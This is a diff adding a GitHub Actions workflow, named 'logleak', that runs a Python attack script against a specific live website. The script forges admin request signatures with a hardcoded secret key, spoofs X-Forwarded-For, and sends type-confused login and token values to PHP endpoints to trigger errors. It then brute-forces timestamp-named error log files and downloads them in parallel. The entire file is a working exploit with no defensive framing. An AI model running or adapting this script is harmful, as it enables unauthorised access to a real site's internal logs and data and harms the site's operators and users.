@@ -1,0 +1,61 @@
+name: logleak
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    steps:
+      - name: trigger and retrieve predictable PHP error logs
+        run: |
+          python3 - <<'PY'
+          import requests,time,base64,datetime,urllib3,concurrent.futures
+          urllib3.disable_warnings(); A='https://wss.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          KEY='FY_ADMIN_2024_SECRET_KEY_X9K2M'
+          def sig(ts):
+            r=0;s=1;n=f'{ts}:{KEY}'
+            for o,c in enumerate(n): v=ord(c); r=(r+v*(o+1))%999999937;s=s*(v%97+1)%999999929
+            return base64.b64encode(f'{ts}.{r*1000000+s%1000000}'.encode()).decode().rstrip('=')
+          def out(tag,r): print(tag,r.status_code,len(r.content),r.headers.get('content-type'),repr(r.text[:2400]),flush=True)
+          def sh_date(ts): return datetime.datetime.fromtimestamp(ts,datetime.timezone(datetime.timedelta(hours=8)))
+          print('=== DIRECTORIES ===',flush=True)
+          for p in ['/api/errors/','/api/logs/','/api/warnings/','/api/errors/2026-12-28/','/errors/','/logs/','/warnings/','/private/errors/2026-12-28/','/private/logs/2026-12-28/','/private/warnings/2026-12-28/']:
+            try: out('DIR '+p,requests.get(A+p,headers=H,timeout=12,verify=False))
+            except Exception as e: print('DIRERR',p,repr(e),flush=True)
+          print('=== TRIGGER FRESH LOGS ===',flush=True)
+          marks=[]
+          ts=int(time.time())
+          # Login type errors: error handler active and timezone Shanghai
+          for pw in [['x'],{'x':'x'}]:
+            marks.append(('login',int(time.time())))
+            try: out('TRIGGER login '+repr(pw),requests.post(A+'/api/EaodLogin.php',json={'usrname':'admin','password':pw,'timestamp':ts,'signature':sig(ts)},headers={**H,'X-Forwarded-For':'203.0.113.88'},timeout=12,verify=False))
+            except Exception as e: print('TRIGERR',repr(pw),repr(e),flush=True)
+            time.sleep(1.2)
+          # Private endpoint type confusion after helper include
+          for ep,body in [('/private/createacc.php',{'action':'list','token':['x']}),('/private/createacc.php',{'action':'list','token':{'x':1}}),('/private/Eaod45071.php',{'email':['x'],'token':[f'{ts}'],'type':'listico','timestamp':ts,'signature':sig(ts)}),('/private/Eaod91328.php',{'email':['x'],'token':[f'{ts}'],'subcom':'load','timestamp':ts,'signature':sig(ts)})]:
+            marks.append((ep,int(time.time())))
+            try: out('TRIGGER '+ep+' '+repr(body),requests.post(A+ep,json=body,headers=H,timeout=12,verify=False))
+            except Exception as e: print('TRIGERR',ep,repr(e),flush=True)
+            time.sleep(1.2)
+          print('=== FETCH GENERATED LOG FILES ===',flush=True)
+          cands=set()
+          for label,t in marks:
+            d=sh_date(t)
+            for delta in range(-2,3):
+              x=d+datetime.timedelta(seconds=delta)
+              date=x.strftime('%Y-%m-%d'); name=x.strftime('%Y-%m-%d_%H-%M-%S.txt')
+              for base in ['/api/errors','/private/errors']:
+                cands.add(f'{base}/{date}/{name}')
+          # Also previous known action timestamps 05:12:48-58 UTC -> 13:12 Shanghai
+          for sec in range(45,60):
+            for base in ['/api/errors','/private/errors']:
+              cands.add(f'{base}/2026-12-28/2026-12-28_13-12-{sec:02d}.txt')
+          def fetch(p):
+            try:
+              r=requests.get(A+p,headers=H,timeout=12,verify=False)
+              if r.status_code not in (403,404): return (p,r.status_code,len(r.content),r.headers.get('content-type'),r.text[:4000])
+            except Exception as e: return (p,'ERR',0,'',repr(e))
+            return None
+          with concurrent.futures.ThreadPoolExecutor(max_workers=10) as ex:
+            for x in ex.map(fetch,sorted(cands)):
+              if x: print('LOG',x,flush=True)
+          PY
